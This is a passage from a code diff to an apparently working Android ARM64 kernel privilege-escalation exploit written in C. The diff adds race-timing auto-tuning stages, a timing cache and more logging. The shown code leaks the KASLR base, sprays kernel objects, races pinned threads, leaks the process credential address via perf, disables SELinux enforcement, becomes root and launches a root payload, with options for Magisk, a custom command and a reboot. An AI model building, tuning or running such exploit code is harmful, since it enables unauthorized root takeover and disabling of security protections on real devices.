-				fprintf(stderr, "[-] unknown --reclaim mode: %s\n", m);
-				return 2;
-			}
-		}
-		else if (!strcmp(argv[i], "-k") && i + 1 < argc)
-			kbase_override = strtoull(argv[++i], NULL, 16);
-		else if (!strcmp(argv[i], "-v") || !strcmp(argv[i], "--verbose"))
-			g_verbose = 1;
-		else if (!strcmp(argv[i], "-u") && i + 1 < argc)
-			g_drop_uid = atoi(argv[++i]);
-		else if (!strcmp(argv[i], "-c") && i + 1 < argc)
-			g_run_cmd = argv[++i];
-		else if (!strcmp(argv[i], "-M") || !strcmp(argv[i], "--magisk"))
-			g_magisk = 1;
-		else if (!strcmp(argv[i], "-R") || !strcmp(argv[i], "--reboot"))
-			g_do_reboot = 1;
-		else if (!strcmp(argv[i], "-h") || !strcmp(argv[i], "--help")) {
-			usage(argv[0]);
-			return 0;
-		} else {
-			usage(argv[0]);
-			return 2;
-		}
-	}
-	setvbuf(stdout, NULL, _IONBF, 0);
+	if (cli.has_max_attempts)
+		g_max_attempts = cli.max_attempts;
+	if (cli.has_pool)
+		g_pool_n = cli.pool;
+	if (cli.has_scans)
+		g_scans = cli.scans;
+	if (cli.has_spray)
+		g_spray = cli.spray;
+	if (cli.has_close_delay)
+		g_close_delay_ns = cli.close_delay_ns;
+	if (cli.has_spin_base)
+		g_spin_base_ns = cli.spin_base_ns;
+	if (cli.has_spin_step)
+		g_spin_step_ns = cli.spin_step_ns;
+	if (cli.has_spin_period)
+		g_spin_period = cli.spin_period;
+	g_run_cmd = cli.run_cmd;
+	g_magisk = cli.magisk;
+	g_do_reboot = cli.reboot;
+	g_drop_uid = cli.drop_uid;
+
 	if (g_scans < 0)
 		g_scans = 0;
 	if (g_scans > 448)
@@ -2535,9 +3230,45 @@ int main(int argc, char **argv)
 		g_spray = 1;
 	if (g_spray > MAX_SPRAY)
 		g_spray = MAX_SPRAY;
-	g_reclaim_mode = select_reclaim_mode(g_reclaim_arg, &g_t);
-	if (g_reclaim_mode < 0)
+
+	if (g_cache_loaded)
+		g_profile_source = cli.manual_timing ? "cache+cli" : "cache";
+	else
+		g_profile_source = cli.manual_timing ? "target+cli" : "target";
+	auto_stages = g_tune || !cli.manual_timing;
+	tune_setup_stages(auto_stages);
+	tune_apply_stage(0);
+	g_tune_stage_start = 0;
+	cache_mode = g_no_cache ? "off" :
+		     (g_tune ? "save-on-success" :
+		      (g_cache_loaded ? "loaded" : "none"));
+	printf("[*] tuning: profile=%s timer_ns=%llu spin=%llu..%llu step=%llu "
+	       "period=%llu max_attempts=%d close_delay_us=%llu stages=%d%s "
+	       "cache=%s path=%s\n",
+	       g_profile_source,
+	       (unsigned long long)g_timeout_ns,
+	       (unsigned long long)g_spin_base_ns,
+	       (unsigned long long)tune_spin_last(g_spin_base_ns,
+						  g_spin_step_ns,
+						  g_spin_period),
+	       (unsigned long long)g_spin_step_ns,
+	       (unsigned long long)g_spin_period,
+	       g_max_attempts,
+	       (unsigned long long)(g_close_delay_ns / 1000ULL),
+	       g_tune_stage_count,
+	       g_tune_stage_count > 1 ? " auto" : "",
+	       cache_mode, TUNE_CACHE_PATH);
+	if (g_tune) {
+		printf("[*] tune mode: fresh sweep; cache will be %s\n",
+		       g_no_cache ? "disabled" : "written on success");
+	}
+	if (!launch_cpu_mask_ok()) {
+		fprintf(stderr, "[-] launch CPU affinity mask %#llx lacks CPUs 2-5; "
+			"cannot run race threads\n",
+			(unsigned long long)g_launch_cpu_mask);
 		return 1;
+	}
+
 	g_freq = ({
 		uint64_t v;
 		__asm__ volatile("mrs %0, cntfrq_el0" : "=r"(v));
@@ -2583,8 +3314,8 @@ int main(int argc, char **argv)
 		printf("[*] dropped to uid=%d gid=%d\n", getuid(), getgid());
 	}
 
-	if (kbase_override)
-		g_kbase = kbase_override;
+	if (cli.kbase_override)
+		g_kbase = cli.kbase_override;
 	else if (leak_kaslr() != 0) {
 		fprintf(stderr, "[-] KASLR leak failed\n");
 		return 1;
@@ -2630,18 +3361,59 @@ int main(int argc, char **argv)
 	usleep(100000);
 
 	t0 = rd_cnt();
+	if (g_tune_stage_count > 1)
+		tune_announce_stage(0);
 	for (i = 0; i < g_max_attempts; i++) {
 		int r;
+		int spin_index;
+		unsigned int bounce_before;
 
-		r = make_attempt(i);
+		if (g_phase == 1 && g_tune_frozen_stage < 0 &&
+		    g_tune_stage_count > 1)
+			tune_select_stage(i);
+		spin_index = i - (int)g_tune_stage_start;
+		bounce_before = g_bounce_count;
+		r = make_attempt(spin_index);
 		if (r < 0)
 			printf("[!] attempt %d setup error\n", i);
 		cleanup_spray();
 		if (g_phase == 1) {
 			if (read_enforce() == 0) {
-				printf("[+] phase1 ok at attempt %d (%.2fs)\n",
-				       i + 1,
+				g_phase1_attempt = i + 1;
+				g_winning_timer_ns = g_timeout_ns_cur;
+				g_winning_spin_ns = g_spin_ns;
+				g_tune_frozen_stage = g_tune_stage_idx;
+				printf("[+] phase1 ok at attempt %d (stage %d/%d "
+				       "'%s', timer_ns=%llu, spin_ns=%llu, %.2fs)\n",
+				       i + 1, g_tune_stage_idx + 1,
+				       g_tune_stage_count,
+				       g_tune_stages[g_tune_stage_idx].name,
+				       (unsigned long long)g_winning_timer_ns,
+				       (unsigned long long)g_winning_spin_ns,
 				       (double)ticks_ns(rd_cnt() - t0) / 1e9);
+				{
+					uint64_t step = g_spin_step_ns ?
+							g_spin_step_ns : 25;
+					uint64_t off = step > UINT64_MAX / 2 ?
+						       UINT64_MAX : 2 * step;
+					uint64_t base = g_winning_spin_ns >= off ?
+							g_winning_spin_ns - off : 0;
+
+					g_timeout_ns = g_winning_timer_ns;
+					g_spin_base_ns = base;
+					g_spin_step_ns = step;
+					g_spin_period = 5;
+					g_tune_stage_start = (uint64_t)i;
+					printf("[+] phase2 timing focus: timer_ns=%llu "
+					       "spin=%llu..%llu step=%llu period=5 "
+					       "(winning spin_ns=%llu)\n",
+					       (unsigned long long)g_timeout_ns,
+					       (unsigned long long)g_spin_base_ns,
+					       (unsigned long long)tune_spin_last(
+						       g_spin_base_ns, step, 5),
+					       (unsigned long long)step,
+					       (unsigned long long)g_winning_spin_ns);
+				}
 				g_cred_addr = perf_cred_leak(2000);
 				if (!g_cred_addr) {
 					fprintf(stderr, "[-] cred leak failed\n");
@@ -2674,7 +3446,7 @@ int main(int argc, char **argv)
 				}
 				rooted = 1;
 				syscall(SYS_setgid, 0);
-				root_rc = root_payload();
+				root_rc = finish_with_root_payload();
 				break;
 			}
 		} else {
@@ -2684,29 +3456,50 @@ int main(int argc, char **argv)
 				       "%.2fs)\n", i + 1,
 				       i + 1 - phase3_start,
 				       (double)ticks_ns(rd_cnt() - t0) / 1e9);
-				root_rc = root_payload();
+				root_rc = finish_with_root_payload();
 				break;
 			}
 		}
-		if (g_verbose && (i < 20 || (i % 100) == 0))
-			printf("[*] attempt %d phase=%d elapsed=%.2fs perm=%d\n",
-			       i + 1, g_phase,
+		if (g_verbose && (i < 50 || (uint64_t)i < g_tune_stage_start + 10 ||
+				  (i % 100) == 0)) {
+			printf("[*] attempt %d phase=%d stage=%d/%d '%s' "
+			       "timer_ns=%llu spin_ns=%llu bounces=%u "
+			       "bind_rc=%d bind_errno=%d setup_rc=%d "
+			       "elapsed=%.2fs perm=%d\n",
+			       i + 1, g_phase, g_tune_stage_idx + 1,
+			       g_tune_stage_count,
+			       g_tune_stages[g_tune_stage_idx].name,
+			       (unsigned long long)g_timeout_ns_cur,
+			       (unsigned long long)g_spin_ns,
+			       g_bounce_count - bounce_before,
+			       g_bret, g_berrno, r,
 			       (double)ticks_ns(rd_cnt() - t0) / 1e9,
 			       read_enforce());
-		if (!g_verbose && (i % 2000) == 1999)
-			printf("[*] attempt %d phase=%d elapsed=%.2fs\n",
-			       i + 1, g_phase,
-			       (double)ticks_ns(rd_cnt() - t0) / 1e9);
+		}
+		if (!g_verbose && (i % 2000) == 1999) {
+			printf("[*] attempt %d phase=%d stage=%d/%d "
+			       "timer_ns=%llu spin_ns=%llu elapsed=%.2fs "
+			       "perm=%d\n",
+			       i + 1, g_phase, g_tune_stage_idx + 1,
+			       g_tune_stage_count,
+			       (unsigned long long)g_timeout_ns_cur,
+			       (unsigned long long)g_spin_ns,
+			       (double)ticks_ns(rd_cnt() - t0) / 1e9,
+			       read_enforce());
+		}
 	}
 	if (!rooted) {
 		if (getuid() == 0) {
 			fprintf(stderr, "[!] cap_bset raise did not complete after %d "
 				"attempts; continuing as root without it\n", i);
 			rooted = 1;
-			root_rc = root_payload();
+			root_rc = finish_with_root_payload();
 		} else {
-			printf("[-] no root after %d attempts (%.2fs)\n", i,
-			       (double)ticks_ns(rd_cnt() - t0) / 1e9);
+			printf("[-] no root after %d attempts (%.2fs, final stage "
+			       "%d/%d '%s')\n", i,
+			       (double)ticks_ns(rd_cnt() - t0) / 1e9,
+			       g_tune_stage_idx + 1, g_tune_stage_count,
+			       g_tune_stages[g_tune_stage_idx].name);
 			if (g_phase >= 2)
 				fprintf(stderr, "[-] SELinux is permissive (initialized=1); "
 					"reboot the device to restore it.\n");
